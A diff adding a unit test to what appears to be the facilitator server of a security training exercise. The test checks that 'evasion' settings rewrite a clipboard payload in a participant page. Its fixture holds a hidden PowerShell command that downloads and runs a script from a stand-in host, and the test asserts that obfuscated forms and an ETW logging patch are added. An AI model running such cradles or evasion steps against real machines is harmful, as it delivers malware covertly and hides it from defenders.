@@ -407,6 +407,62 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion = 'off'
                     server._difficulty = 'normal'
 
+    def test_evasion_modifies_clipboard_cradle(self):
+        """Toggling evasion rewrites the PAYLOAD_COMMAND in the participant index.html."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                'const DEFAULT_PAYLOAD = PAYLOAD_COMMAND;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion', 'off'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable standard evasion
+                    body = json.dumps({'level': 'standard'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('msiInit', html)
+                    self.assertIn('Net.WebClient', html)
+                    self.assertNotIn('iwr ', html)
+                    self.assertIn('test.example.com', html)
+                    # Switch to full — adds ETW patch
+                    body = json.dumps({'level': 'full'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('PSEtwLogProvider', html)
+                    # Revert to off — restores original iwr format
+                    body = json.dumps({'level': 'off'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('iwr ', html)
+                    self.assertNotIn('msiInit', html)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion = 'off'
+
     def test_cors_preflight(self):
         """OPTIONS requests return CORS headers for the in-page console."""
         with tempfile.TemporaryDirectory() as temporary:
